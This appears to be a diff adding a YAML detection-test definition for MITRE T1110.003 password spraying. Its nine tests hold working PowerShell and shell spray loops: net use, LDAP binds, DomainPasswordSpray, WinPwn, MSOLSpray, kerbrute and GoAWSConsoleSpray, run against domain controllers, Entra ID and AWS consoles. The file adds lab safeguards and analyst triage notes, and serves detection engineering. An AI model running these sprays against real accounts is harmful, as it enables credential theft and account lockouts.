@@ -1,0 +1,656 @@
+attack_technique: T1110.003
+display_name: 'Brute Force: Password Spraying'
+tactics:
+  - credential-access
+description: |
+  Adversaries try one or two common passwords against many accounts, staying under lockout thresholds, against domain controllers (SMB, LDAP, Kerberos), Microsoft Entra ID and Microsoft 365, and cloud consoles.
+
+  By default these tests spray account names that do not exist, so the failed-logon events are produced without any risk of locking out real users; put lab test accounts in user_list to try real ones. The tests that would spray every account in a domain or tenant need explicit confirmation, and on-premises tests check the domain lockout threshold first.
+defenses:
+  - Smart lockout and banned-password lists (Entra ID Password Protection, also on-premises).
+  - MFA everywhere, and alerting on many failed logons across accounts from one source.
+tests:
+  - id: 2210712d-fafa-47dc-8ff7-66278be61f68
+    name: Password sprayed with net use to IPC$
+    description: Tries one password for each account by mapping the logon server's IPC$ share with net use, the simplest
+      spray from a command prompt.
+    source:
+      type: art
+      art_guid: 90bc2e54-6c84-47a5-9439-0a2a92b4b175
+      art_name: Password Spray all Domain Users
+      changes: Sprays only the accounts in user_list, which by default are names that do not exist, so the failed-logon
+        events are produced without any risk of locking out real users (ART sprays every user in the domain); skipped
+        unless domain-joined and the domain lockout threshold is Never or at least 5; the password and account list
+        are inputs; success checks every account was tried.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      user_list:
+        description: Comma-separated accounts to try. The default names do not exist, so only failed-logon events
+          are produced; put lab test accounts here to test real ones.
+        type: string
+        default: simtest-spray-1,simtest-spray-2,simtest-spray-3,simtest-spray-4,simtest-spray-5
+      password:
+        description: Password to try (test value).
+        type: string
+        default: Spring2020
+    dependencies:
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+      - check: |
+          $t = (net accounts /domain | Select-String "Lockout threshold").ToString()
+          if ($t -match "Never" -or ([int]($t -replace "\D", "")) -ge 5) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The domain's lockout threshold is Never or at least 5, so one attempt per account cannot lock
+          anyone out
+    execute:
+      shell: powershell
+      command: |
+        "#{user_list}".Split(",") | ForEach-Object { $_.Trim() } | Where-Object { $_ } | Set-Content "$env:TEMP\simtest-T1110.003-users.txt"
+        $n = 0
+        foreach ($u in Get-Content "$env:TEMP\simtest-T1110.003-users.txt") {
+          $n++
+          cmd.exe /c "net use %logonserver%\IPC$ /user:`"%userdomain%\$u`" `"#{password}`" 1>NUL 2>&1 && echo [*] $($u):#{password} && net use /delete %logonserver%\IPC$ > NUL"
+        }
+        Write-Output "tried $n accounts"
+        if ($n -eq 0) { exit 1 }
+        exit 0
+    success_criteria: Every account in the list gets one logon attempt.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\simtest-T1110.003-users.txt" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\simtest-T1110.003-users.txt")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Many failed logons for different accounts from one source with the same password (Security 4625 and
+        4771 on domain controllers, 4776 for NTLM, Entra ID sign-in logs error 50126, CloudTrail ConsoleLogin failures),
+        net use to IPC$ in a loop, LDAP binds from workstations, and kerbrute, DomainPasswordSpray or MSOLSpray in
+        process and script logs.
+      false_positives: Misconfigured services retrying an old password fail for one account repeatedly; spraying is
+        one or two failures across many accounts.
+    references:
+      - https://attack.mitre.org/techniques/T1110/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1110.003/T1110.003.yaml
+
+  - id: f022edeb-a6dd-42a3-a7e5-7c785217fdc4
+    name: Password sprayed with DomainPasswordSpray
+    description: Loads dafthack's DomainPasswordSpray and tries one password against the account list.
+    source:
+      type: art
+      art_guid: 263ae743-515f-4786-ac7d-41ef3a0d4b2b
+      art_name: Password Spray (DomainPasswordSpray)
+      changes: Sprays only the accounts in user_list, which by default are names that do not exist, so the failed-logon
+        events are produced without any risk of locking out real users (ART sprays every user in the domain); skipped
+        unless domain-joined and the domain lockout threshold is Never or at least 5; DomainPasswordSpray comes from
+        the hash-pinned manifest at the commit ART uses (ART downloads it at run time) and is given the account list;
+        it also skips accounts close to lockout by itself; success checks the spray ran.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    input_arguments:
+      user_list:
+        description: Comma-separated accounts to try. The default names do not exist, so only failed-logon events
+          are produced; put lab test accounts here to test real ones.
+        type: string
+        default: simtest-spray-1,simtest-spray-2,simtest-spray-3,simtest-spray-4,simtest-spray-5
+      password:
+        description: Password to try (test value).
+        type: string
+        default: Spring2017
+      domain:
+        description: Domain.
+        type: string
+        default: $Env:USERDOMAIN
+    dependencies:
+      - tool: domainpasswordspray
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+      - check: |
+          $t = (net accounts /domain | Select-String "Lockout threshold").ToString()
+          if ($t -match "Never" -or ([int]($t -replace "\D", "")) -ge 5) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The domain's lockout threshold is Never or at least 5, so one attempt per account cannot lock
+          anyone out
+    execute:
+      shell: powershell
+      command: |
+        "#{user_list}".Split(",") | ForEach-Object { $_.Trim() } | Where-Object { $_ } | Set-Content "$env:TEMP\simtest-T1110.003-users.txt"
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:domainpasswordspray}")
+        if (-not (Get-Command Invoke-DomainPasswordSpray -ErrorAction SilentlyContinue)) { Write-Error "DomainPasswordSpray did not load (blocked?)"; exit 1 }
+        try { Invoke-DomainPasswordSpray -UserList "$env:TEMP\simtest-T1110.003-users.txt" -Password "#{password}" -Domain #{domain} -Force -ErrorAction Stop } catch { Write-Error $_; exit 1 }
+        exit 0
+    success_criteria: DomainPasswordSpray tries the password on every account in the list.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\simtest-T1110.003-users.txt" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\simtest-T1110.003-users.txt")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Many failed logons for different accounts from one source with the same password (Security 4625 and
+        4771 on domain controllers, 4776 for NTLM, Entra ID sign-in logs error 50126, CloudTrail ConsoleLogin failures),
+        net use to IPC$ in a loop, LDAP binds from workstations, and kerbrute, DomainPasswordSpray or MSOLSpray in
+        process and script logs.
+      false_positives: Misconfigured services retrying an old password fail for one account repeatedly; spraying is
+        one or two failures across many accounts.
+    references:
+      - https://attack.mitre.org/techniques/T1110/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1110.003/T1110.003.yaml
+      - https://github.com/dafthack/DomainPasswordSpray
+
+  - id: 50249f46-2222-40da-9307-d6120cd7b4fd
+    name: Password sprayed with LDAP binds to a domain controller
+    description: Tries one password for each account with an LDAP bind to the domain controller, using NTLM or Kerberos.
+    source:
+      type: art
+      art_guid: f14d956a-5b6e-4a93-847f-0c415142f07d
+      art_name: Password spray all Active Directory domain users with a single password via LDAP against domain controller
+        (NTLM or Kerberos)
+      changes: Sprays only the accounts in user_list, which by default are names that do not exist, so the failed-logon
+        events are produced without any risk of locking out real users (ART sprays every user in the domain); skipped
+        unless domain-joined and the domain lockout threshold is Never or at least 5 (ART lists every enabled user
+        with Get-ADUser); ART's bind loop is used as is; success checks every account was tried.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      user_list:
+        description: Comma-separated accounts to try. The default names do not exist, so only failed-logon events
+          are produced; put lab test accounts here to test real ones.
+        type: string
+        default: simtest-spray-1,simtest-spray-2,simtest-spray-3,simtest-spray-4,simtest-spray-5
+      password:
+        description: Password to try (test value).
+        type: string
+        default: P@ssw0rd!
+      domain:
+        description: Domain (DNS name).
+        type: string
+        default: $env:UserDnsDomain
+      auth:
+        description: NTLM or Kerberos.
+        type: string
+        default: NTLM
+    dependencies:
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+      - check: |
+          $t = (net accounts /domain | Select-String "Lockout threshold").ToString()
+          if ($t -match "Never" -or ([int]($t -replace "\D", "")) -ge 5) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The domain's lockout threshold is Never or at least 5, so one attempt per account cannot lock
+          anyone out
+    execute:
+      shell: powershell
+      command: |
+        "#{user_list}".Split(",") | ForEach-Object { $_.Trim() } | Where-Object { $_ } | Set-Content "$env:TEMP\simtest-T1110.003-users.txt"
+        if ("#{auth}".ToLower() -NotIn @("ntlm","kerberos")) {
+          Write-Host "Only 'NTLM' and 'Kerberos' auth methods are supported"
+          exit 1
+        }
+
+        $DomainUsers = Get-Content "$env:TEMP\simtest-T1110.003-users.txt"
+
+        [System.Reflection.Assembly]::LoadWithPartialName("System.DirectoryServices.Protocols") | Out-Null
+        $di = new-object System.DirectoryServices.Protocols.LdapDirectoryIdentifier("#{domain}",389)
+
+        $DomainUsers | Foreach-Object {
+          $user = $_
+          $password = '#{password}'
+
+          $credz = new-object System.Net.NetworkCredential($user, $password, "#{domain}")
+          $conn = new-object System.DirectoryServices.Protocols.LdapConnection($di, $credz, [System.DirectoryServices.Protocols.AuthType]::#{auth})
+          try {
+            Write-Host " [-] Attempting ${password} on account ${user}."
+            $conn.bind()
+            # if credentials aren't correct, it will break just above and goes into catch block, so if we're here we can display success
+            Write-Host " [!] ${user}:${password} are valid credentials!"
+          } catch {
+            Write-Host $_.Exception.Message
+          }
+        }
+        Write-Host "End of password spraying"
+        if (@(Get-Content "$env:TEMP\simtest-T1110.003-users.txt").Count -eq 0) { exit 1 }
+        exit 0
+    success_criteria: Every account in the list gets one LDAP bind attempt.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\simtest-T1110.003-users.txt" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\simtest-T1110.003-users.txt")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Many failed logons for different accounts from one source with the same password (Security 4625 and
+        4771 on domain controllers, 4776 for NTLM, Entra ID sign-in logs error 50126, CloudTrail ConsoleLogin failures),
+        net use to IPC$ in a loop, LDAP binds from workstations, and kerbrute, DomainPasswordSpray or MSOLSpray in
+        process and script logs.
+      false_positives: Misconfigured services retrying an old password fail for one account repeatedly; spraying is
+        one or two failures across many accounts.
+    references:
+      - https://attack.mitre.org/techniques/T1110/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1110.003/T1110.003.yaml
+
+  - id: 6064a088-b83a-4745-871c-9dcfb9a400a1
+    name: Password sprayed against Entra ID with the AzureAD module
+    description: Tries one password for each account in the list by signing in with Connect-AzureAD.
+    source:
+      type: art
+      art_guid: a8aa2d3e-1c52-4016-bc73-0f8854cfa80a
+      art_name: Password spray all Azure AD users with a single password
+      changes: The accounts to try are an input with no default (ART signs in with a valid account, lists every user
+        in the tenant and sprays them all); the AzureAD module must already be installed and still work, which is
+        no longer certain since Microsoft retired it; success checks every account was tried.
+    platforms:
+      - entra-id
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      user_list:
+        description: 'Comma-separated user principal names to try. Required: use lab test accounts only, because failed
+          sign-ins count towards smart lockout.'
+        type: string
+        default: ''
+      password:
+        description: Password to try (test value).
+        type: string
+        default: P@ssw0rd!
+    dependencies:
+      - check: if ((Get-Module -ListAvailable AzureAD) -and "#{user_list}") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The AzureAD module is installed and user_list is set
+    execute:
+      shell: powershell
+      command: |
+        "#{user_list}".Split(",") | ForEach-Object { $_.Trim() } | Where-Object { $_ } | Set-Content "$env:TEMP\simtest-T1110.003-users.txt"
+        Import-Module -Name AzureAD -ErrorAction Stop
+        $PWord = ConvertTo-SecureString -String "#{password}" -AsPlainText -Force
+        $n = 0
+        foreach ($user in Get-Content "$env:TEMP\simtest-T1110.003-users.txt") {
+          $n++
+          $Credential = New-Object System.Management.Automation.PSCredential -ArgumentList $user, $PWord
+          try { Connect-AzureAD -Credential $Credential -ErrorAction Stop | Out-Null; Write-Output " [!] ${user}:#{password} are valid"; Disconnect-AzureAD | Out-Null }
+          catch { Write-Output " [-] $user failed" }
+        }
+        if ($n -eq 0) { exit 1 }
+        exit 0
+    success_criteria: Every account in the list gets one sign-in attempt.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\simtest-T1110.003-users.txt" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\simtest-T1110.003-users.txt")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Many failed logons for different accounts from one source with the same password (Security 4625 and
+        4771 on domain controllers, 4776 for NTLM, Entra ID sign-in logs error 50126, CloudTrail ConsoleLogin failures),
+        net use to IPC$ in a loop, LDAP binds from workstations, and kerbrute, DomainPasswordSpray or MSOLSpray in
+        process and script logs.
+      false_positives: Misconfigured services retrying an old password fail for one account repeatedly; spraying is
+        one or two failures across many accounts.
+    references:
+      - https://attack.mitre.org/techniques/T1110/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1110.003/T1110.003.yaml
+
+  - id: 2b406976-dfe7-409f-a79f-9081dbaa4f5a
+    name: Every domain account sprayed with empty passwords by WinPwn
+    description: Loads WinPwn and runs domainpassspray -emptypasswords, which tries an empty password against every
+      account in the domain. WinPwn downloads further scripts from GitHub while it runs.
+    source:
+      type: art
+      art_guid: 5ccf4bbd-7bf6-43fc-83ac-d9e38aff1d82
+      art_name: WinPwn - DomainPasswordSpray Attacks
+      changes: WinPwn comes from the hash-pinned manifest; because WinPwn sprays the whole domain and takes no account
+        list, the test is skipped unless you confirm with --arg confirm_spray_whole_domain=yes and the lockout threshold
+        is Never or at least 5; runs in its own folder, which cleanup removes and verifies; success checks the function
+        loaded and finished.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      confirm_spray_whole_domain:
+        description: Set to yes to confirm every account in this lab domain may be sprayed.
+        type: string
+        default: 'no'
+    dependencies:
+      - tool: winpwn
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+      - check: |
+          $t = (net accounts /domain | Select-String "Lockout threshold").ToString()
+          if ($t -match "Never" -or ([int]($t -replace "\D", "")) -ge 5) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The domain's lockout threshold is Never or at least 5, so one attempt per account cannot lock
+          anyone out
+      - check: try { Invoke-WebRequest -Uri "https://raw.githubusercontent.com" -Method Head -UseBasicParsing -TimeoutSec
+          15 | Out-Null; exit 0 } catch { if ($_.Exception.Response) { exit 0 } else { exit 1 } }
+        shell: powershell
+        description: GitHub (raw.githubusercontent.com) is reachable for WinPwn's own downloads
+      - check: if ("#{confirm_spray_whole_domain}" -eq "yes") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: confirm_spray_whole_domain is yes
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-winpwn-domainpassspray" | Out-Null
+        Set-Location "$env:TEMP\simtest-winpwn-domainpassspray"
+        $S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:winpwn}")
+        if (-not (Get-Command domainpassspray -ErrorAction SilentlyContinue)) { Write-Error "WinPwn did not load (blocked?)"; exit 1 }
+        try { domainpassspray -consoleoutput -noninteractive -emptypasswords } catch { Write-Error $_; exit 1 }
+      timeout_seconds: 1800
+    success_criteria: WinPwn tries an empty password on every domain account.
+    cleanup:
+      shell: powershell
+      command: |
+        Set-Location $env:TEMP
+        Remove-Item "$env:TEMP\simtest-winpwn-domainpassspray" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:TEMP\simtest-winpwn-domainpassspray") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Many failed logons for different accounts from one source with the same password (Security 4625 and
+        4771 on domain controllers, 4776 for NTLM, Entra ID sign-in logs error 50126, CloudTrail ConsoleLogin failures),
+        net use to IPC$ in a loop, LDAP binds from workstations, and kerbrute, DomainPasswordSpray or MSOLSpray in
+        process and script logs. AMSI and 4104 show WinPwn.
+      false_positives: Authorised penetration tests.
+    references:
+      - https://attack.mitre.org/techniques/T1110/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1110.003/T1110.003.yaml
+      - https://github.com/S3cur3Th1sSh1t/WinPwn
+
+  - id: 9faec1a0-f494-461b-814d-cd3d10806375
+    name: Password sprayed with LDAP DirectoryEntry binds (DomainPasswordSpray Light)
+    description: Tries one password for each account by binding to the domain's LDAP root with System.DirectoryServices.DirectoryEntry.
+    source:
+      type: art
+      art_guid: b15bc9a5-a4f3-4879-9304-ea0011ace63a
+      art_name: Password Spray Invoke-DomainPasswordSpray Light
+      changes: Sprays only the accounts in user_list, which by default are names that do not exist, so the failed-logon
+        events are produced without any risk of locking out real users (ART sprays every user in the domain); skipped
+        unless domain-joined and the domain lockout threshold is Never or at least 5 (ART's prerequisite lists every
+        user with net users /domain); ART's function is used as is; success checks it finished.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      user_list:
+        description: Comma-separated accounts to try. The default names do not exist, so only failed-logon events
+          are produced; put lab test accounts here to test real ones.
+        type: string
+        default: simtest-spray-1,simtest-spray-2,simtest-spray-3,simtest-spray-4,simtest-spray-5
+      password:
+        description: Password to try (test value).
+        type: string
+        default: Spring2020
+    dependencies:
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+      - check: |
+          $t = (net accounts /domain | Select-String "Lockout threshold").ToString()
+          if ($t -match "Never" -or ([int]($t -replace "\D", "")) -ge 5) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The domain's lockout threshold is Never or at least 5, so one attempt per account cannot lock
+          anyone out
+    execute:
+      shell: powershell
+      command: |
+        "#{user_list}".Split(",") | ForEach-Object { $_.Trim() } | Where-Object { $_ } | Set-Content "$env:TEMP\simtest-T1110.003-users.txt"
+        $out = & {
+        function Invoke-dpsLight ($Password, $userlist) {
+        $users = Get-Content $userlist
+        $Domain = "LDAP://" + ([ADSI]"").distinguishedName
+        foreach ($User in $users) {
+          $Domain_check = New-Object System.DirectoryServices.DirectoryEntry($Domain, $User, $Password)
+          if ($Domain_check.name -ne $null) {
+            Write-Host -ForegroundColor Green "Password found for User:$User Password:$Password"
+          }
+          else { Write-Host ". " -NoNewline}
+        }
+        Write-Host -ForegroundColor green "Finished"
+        }
+        Invoke-dpsLight "#{password}" "$env:TEMP\simtest-T1110.003-users.txt"
+        } 6>&1 | Out-String
+        Write-Output $out
+        if ($out -notmatch 'Finished') { exit 1 }
+        exit 0
+    success_criteria: Every account in the list gets one LDAP bind attempt.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\simtest-T1110.003-users.txt" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\simtest-T1110.003-users.txt")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Many failed logons for different accounts from one source with the same password (Security 4625 and
+        4771 on domain controllers, 4776 for NTLM, Entra ID sign-in logs error 50126, CloudTrail ConsoleLogin failures),
+        net use to IPC$ in a loop, LDAP binds from workstations, and kerbrute, DomainPasswordSpray or MSOLSpray in
+        process and script logs.
+      false_positives: Misconfigured services retrying an old password fail for one account repeatedly; spraying is
+        one or two failures across many accounts.
+    references:
+      - https://attack.mitre.org/techniques/T1110/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1110.003/T1110.003.yaml
+
+  - id: 56fd6134-49da-422d-a284-491fc32d7362
+    name: Password sprayed against Microsoft Online with MSOLSpray
+    description: Uses dafthack's MSOLSpray to try one password for each account against login.microsoft.com.
+    source:
+      type: art
+      art_guid: f3a10056-0160-4785-8744-d9bd7c12dc39
+      art_name: Password Spray Microsoft Online Accounts with MSOLSpray (Azure/O365)
+      changes: MSOLSpray comes from the hash-pinned manifest at the commit ART uses; the accounts are an input with
+        no default (lab test accounts only, because failed sign-ins count towards smart lockout); success checks the
+        spray ran.
+    platforms:
+      - entra-id
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      user_list:
+        description: 'Comma-separated user principal names to try. Required: use lab test accounts only, because failed
+          sign-ins count towards smart lockout.'
+        type: string
+        default: ''
+      password:
+        description: Password to try (test value).
+        type: string
+        default: P@ssword1
+    dependencies:
+      - tool: msolspray
+      - check: if ("#{user_list}") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: user_list is set
+    execute:
+      shell: powershell
+      command: |
+        "#{user_list}".Split(",") | ForEach-Object { $_.Trim() } | Where-Object { $_ } | Set-Content "$env:TEMP\simtest-T1110.003-users.txt"
+        Import-Module "#{tool:msolspray}" -Force
+        if (-not (Get-Command Invoke-MSOLSpray -ErrorAction SilentlyContinue)) { Write-Error "MSOLSpray did not load (blocked?)"; exit 1 }
+        try { Invoke-MSOLSpray -UserList "$env:TEMP\simtest-T1110.003-users.txt" -Password "#{password}" -ErrorAction Stop } catch { Write-Error $_; exit 1 }
+        exit 0
+    success_criteria: MSOLSpray tries the password on every account in the list.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\simtest-T1110.003-users.txt" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\simtest-T1110.003-users.txt")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Many failed logons for different accounts from one source with the same password (Security 4625 and
+        4771 on domain controllers, 4776 for NTLM, Entra ID sign-in logs error 50126, CloudTrail ConsoleLogin failures),
+        net use to IPC$ in a loop, LDAP binds from workstations, and kerbrute, DomainPasswordSpray or MSOLSpray in
+        process and script logs.
+      false_positives: Misconfigured services retrying an old password fail for one account repeatedly; spraying is
+        one or two failures across many accounts.
+    references:
+      - https://attack.mitre.org/techniques/T1110/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1110.003/T1110.003.yaml
+      - https://github.com/dafthack/MSOLSpray
+
+  - id: a4f70f57-fced-4def-93e3-e94f6479c94b
+    name: Password sprayed over Kerberos with kerbrute
+    description: Uses kerbrute passwordspray to try one password for each account in a list through Kerberos pre-authentication.
+    source:
+      type: art
+      art_guid: c6f25ec3-6475-47a9-b75d-09ac593c5ecb
+      art_name: Password Spray using Kerbrute Tool
+      changes: kerbrute and ART's account list (test1 to test5, names that normally do not exist) come from the hash-pinned
+        manifest; skipped unless domain-joined and the lockout threshold is Never or at least 5; success checks kerbrute
+        finished.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    input_arguments:
+      domaincontroller:
+        description: Domain controller.
+        type: string
+        default: $ENV:userdnsdomain
+      domain:
+        description: Domain.
+        type: string
+        default: $ENV:userdomain
+      password:
+        description: Password to try (test value).
+        type: string
+        default: password132
+    dependencies:
+      - tool: kerbrute
+      - tool: art-t1110-003-userlist
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+      - check: |
+          $t = (net accounts /domain | Select-String "Lockout threshold").ToString()
+          if ($t -match "Never" -or ([int]($t -replace "\D", "")) -ge 5) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The domain's lockout threshold is Never or at least 5, so one attempt per account cannot lock
+          anyone out
+    execute:
+      shell: powershell
+      command: |
+        & "#{tool:kerbrute}" passwordspray --dc #{domaincontroller} -d #{domain} "#{tool:art-t1110-003-userlist}" #{password}
+        if ($LASTEXITCODE -ne 0) { exit 1 }
+        exit 0
+    success_criteria: kerbrute tries the password on every account in the list.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Many failed logons for different accounts from one source with the same password (Security 4625 and
+        4771 on domain controllers, 4776 for NTLM, Entra ID sign-in logs error 50126, CloudTrail ConsoleLogin failures),
+        net use to IPC$ in a loop, LDAP binds from workstations, and kerbrute, DomainPasswordSpray or MSOLSpray in
+        process and script logs. Kerberos AS-REQs for many accounts from one host (4771 and 4768).
+      false_positives: Misconfigured services retrying an old password fail for one account repeatedly; spraying is
+        one or two failures across many accounts.
+    references:
+      - https://attack.mitre.org/techniques/T1110/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1110.003/T1110.003.yaml
+
+  - id: bbf9847d-33be-4d5b-ab1a-feec2686f52c
+    name: AWS console logins sprayed with GoAWSConsoleSpray
+    description: Uses GoAWSConsoleSpray to try passwords for IAM users at the AWS console sign-in page of an account.
+    source:
+      type: art
+      art_guid: 9c10d16b-20b1-403a-8e67-50ef7117ed4e
+      art_name: AWS - Password Spray an AWS using GoAWSConsoleSpray
+      changes: The tool is cloned over HTTPS at a fixed commit (ART clones the latest over SSH, which needs a GitHub
+        key); the user and password lists are ART's (user1 and user2, which normally do not exist); the AWS account
+        ID is required; cleanup removes the clone and is verified; success checks the tool ran.
+    platforms:
+      - aws
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      aws_account_id:
+        description: AWS account ID to spray. Required.
+        type: string
+        default: ''
+    dependencies:
+      - check: command -v go >/dev/null 2>&1 && command -v git >/dev/null 2>&1 && [ -n "#{aws_account_id}" ]
+        shell: sh
+        description: go and git are installed and aws_account_id is set
+    execute:
+      shell: sh
+      command: |
+        rm -rf /tmp/simtest-GoAWSConsoleSpray
+        git clone -q https://github.com/WhiteOakSecurity/GoAWSConsoleSpray.git /tmp/simtest-GoAWSConsoleSpray || exit 1
+        cd /tmp/simtest-GoAWSConsoleSpray && git checkout -q 0e5d513713fc0724247cc93f82c728e07866e959 || exit 1
+        printf "user1\nuser2\n" > /tmp/simtest-GoAWSConsoleSpray/users.txt
+        printf "password\npassword2\n" > /tmp/simtest-GoAWSConsoleSpray/passwords.txt
+        go run main.go GoAWSConsoleSpray -a #{aws_account_id} -u /tmp/simtest-GoAWSConsoleSpray/users.txt -p /tmp/simtest-GoAWSConsoleSpray/passwords.txt || exit 1
+      timeout_seconds: 900
+    success_criteria: GoAWSConsoleSpray tries each password for each user.
+    cleanup:
+      shell: sh
+      command: rm -rf "/tmp/simtest-GoAWSConsoleSpray"
+      verify: '[ ! -e "/tmp/simtest-GoAWSConsoleSpray" ]'
+    analyst_notes:
+      triage: Many failed logons for different accounts from one source with the same password (Security 4625 and
+        4771 on domain controllers, 4776 for NTLM, Entra ID sign-in logs error 50126, CloudTrail ConsoleLogin failures),
+        net use to IPC$ in a loop, LDAP binds from workstations, and kerbrute, DomainPasswordSpray or MSOLSpray in
+        process and script logs.
+      false_positives: Misconfigured services retrying an old password fail for one account repeatedly; spraying is
+        one or two failures across many accounts.
+    references:
+      - https://attack.mitre.org/techniques/T1110/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1110.003/T1110.003.yaml
+      - https://github.com/WhiteOakSecurity/GoAWSConsoleSpray
